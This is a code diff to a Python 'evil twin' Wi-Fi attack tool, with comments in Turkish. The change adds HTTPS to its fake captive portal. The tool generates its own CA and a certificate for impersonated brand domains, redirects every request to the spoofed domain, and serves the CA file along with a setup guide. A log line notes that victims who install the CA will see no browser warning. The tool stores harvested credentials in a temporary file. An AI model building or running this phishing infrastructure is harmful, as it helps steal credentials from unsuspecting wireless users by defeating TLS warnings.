@@ -13,8 +13,69 @@ import subprocess
 import threading
 import time
 import http.server
+import ssl
+import shutil
+import tempfile
 
 import portals
+
+CERT_DIR = os.path.join(tempfile.gettempdir(), "crypton_et_certs")
+
+# Sertifikada yer alacak alan adları (tüm portal domainleri + gateway IP)
+CERT_DOMAINS = list(portals.PORTAL_DOMAINS.values()) + ["10.0.0.1", "localhost"]
+
+
+def find_openssl():
+    p = shutil.which("openssl")
+    if p:
+        return p
+    # Windows'ta Git ile gelen openssl yolları
+    for c in (r"C:\Program Files\Git\usr\bin\openssl.exe",
+              r"C:\Program Files (x86)\Git\usr\bin\openssl.exe",
+              os.path.expandvars(r"%LOCALAPPDATA%\Programs\Git\usr\bin\openssl.exe")):
+        if os.path.exists(c):
+            return c
+    return None
+
+
+def ensure_certs(log=None):
+    """CA + sunucu sertifikasını üretir (varsa yeniden üretmez).
+    Dönüş: (server_crt, server_key, ca_crt) veya None."""
+    crt = os.path.join(CERT_DIR, "server.crt")
+    key = os.path.join(CERT_DIR, "server.key")
+    ca = os.path.join(CERT_DIR, "ca.crt")
+    if os.path.exists(crt) and os.path.exists(key) and os.path.exists(ca):
+        return crt, key, ca
+    openssl = find_openssl()
+    if not openssl:
+        if log:
+            log("⚠ openssl bulunamadı - HTTPS devre dışı, HTTP kullanılacak.")
+        return None
+    os.makedirs(CERT_DIR, exist_ok=True)
+    san = ",".join(f"DNS:{d}" if not d.replace(".", "").isdigit()
+                   else f"IP:{d}" for d in CERT_DOMAINS)
+    san_file = os.path.join(CERT_DIR, "san.cnf")
+    with open(san_file, "w") as f:
+        f.write(f"[req]\ndistinguished_name=dn\n[dn]\n[v3]\nsubjectAltName={san}\n")
+    cmds = [
+        f'"{openssl}" req -x509 -newkey rsa:2048 -nodes -keyout "{CERT_DIR}/ca.key" '
+        f'-out "{ca}" -days 3650 -subj "/CN=Crypton Evil Twin CA"',
+        f'"{openssl}" req -newkey rsa:2048 -nodes -keyout "{key}" '
+        f'-out "{CERT_DIR}/server.csr" -subj "/CN={CERT_DOMAINS[0]}"',
+        f'"{openssl}" x509 -req -in "{CERT_DIR}/server.csr" -CA "{ca}" '
+        f'-CAkey "{CERT_DIR}/ca.key" -CAcreateserial -out "{crt}" '
+        f'-days 3650 -extfile "{san_file}" -extensions v3',
+    ]
+    for c in cmds:
+        r = subprocess.run(c, shell=True, capture_output=True, text=True,
+                           encoding="utf-8", errors="replace")
+        if r.returncode != 0:
+            if log:
+                log(f"⚠ Sertifika komutu hata verdi: {r.stderr[:200]}")
+            return None
+    if log:
+        log(f"🔐 Sertifikalar üretildi: {CERT_DIR}")
+    return crt, key, ca
 
 CREDS_FILE = "/tmp/evil_twin_creds.txt"
 
@@ -354,18 +415,63 @@ bind-interfaces
         template = label_to_key.get(label, label)
         html = portals.get_portal_html(template)
         domain = portals.get_portal_domain(template)
-        self.log(f"🌐 Portal adresi: http://{domain}/")
+
+        certs = ensure_certs(log=self.log)
+        if certs:
+            server_crt, server_key, ca_crt = certs
+            ssl_ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+            ssl_ctx.load_cert_chain(server_crt, server_key)
+            self.log(f"🌐 Portal: https://{domain}/ (HTTPS aktif)")
+            self.log(f"📜 Kurban cihazına CA kurulursa uyarı görünmez: "
+                     f"{ca_crt}")
+        else:
+            ssl_ctx = None
+            self.log(f"🌐 Portal: http://{domain}/ (HTTP)")
 
         class PortalHandler(http.server.BaseHTTPRequestHandler):
             def do_GET(self):
-                # Adres çubuğunda IP yerine marka alan adı görünsün:
-                # farklı bir Host ile gelirse 302 ile alan adına yönlendir.
                 host = (self.headers.get("Host") or "").split(":")[0]
+                # Sertifika kurulum rehberi (her Host'tan erişilebilir)
+                if self.path == "/cert-setup":
+                    guide = portals.cert_guide_html(domain)
+                    self.send_response(200)
+                    self.send_header("Content-type", "text/html; charset=utf-8")
+                    self.end_headers()
+                    self.wfile.write(guide.encode())
+                    return
+                # CA sertifikası indirme yolu
+                if self.path == "/ca.crt":
+                    if certs:
+                        try:
+                            with open(certs[2], "rb") as f:
+                                data = f.read()
+                            self.send_response(200)
+                            self.send_header("Content-type",
+                                             "application/x-x509-ca-cert")
+                            self.end_headers()
+                            self.wfile.write(data)
+                        except Exception:
+                            self.send_error(404)
+                    else:
+                        self.send_error(404)
+                    return
+                # HTTPS sunucusunda direkt portal göster
+                if ssl_ctx:
+                    if host != domain:
+                        self.send_response(302)
+                        self.send_header("Location", f"https://{domain}/")
+                        self.end_headers()
+                        return
+                    self.send_response(200)
+                    self.send_header("Content-type", "text/html; charset=utf-8")
+                    self.end_headers()
+                    self.wfile.write(html.encode())
+                    return
+                # HTTP modu: alan adına yönlendir
                 if host != domain:
                     self.send_response(302)
                     self.send_header("Location", f"http://{domain}/")
                     self.end_headers()
-                    self.wfile.write(b"")
                     return
                 self.send_response(200)
                 self.send_header("Content-type", "text/html; charset=utf-8")
@@ -388,10 +494,17 @@ bind-interfaces
                 pass
 
         try:
-            server = http.server.HTTPServer(("0.0.0.0", 80), PortalHandler)
-            server.serve_forever()
+            if certs:
+                https_server = http.server.HTTPServer(("0.0.0.0", 443),
+                                                      PortalHandler)
+                https_server.socket = ssl_ctx.wrap_socket(https_server.socket,
+                                                          server_side=True)
+                threading.Thread(target=https_server.serve_forever,
+                                 daemon=True).start()
+            http_server = http.server.HTTPServer(("0.0.0.0", 80), PortalHandler)
+            http_server.serve_forever()
         except Exception as e:
-            self.log(f"Portal hatası (port 80 meşgul olabilir): {e}")
+            self.log(f"Portal hatası (port 80/443 meşgul olabilir): {e}")
 
     def _get_portal_html(self, template):
         # Combobox'ta etiket seçilir; etiket -> şablon anahtarı çevirisi yapılır
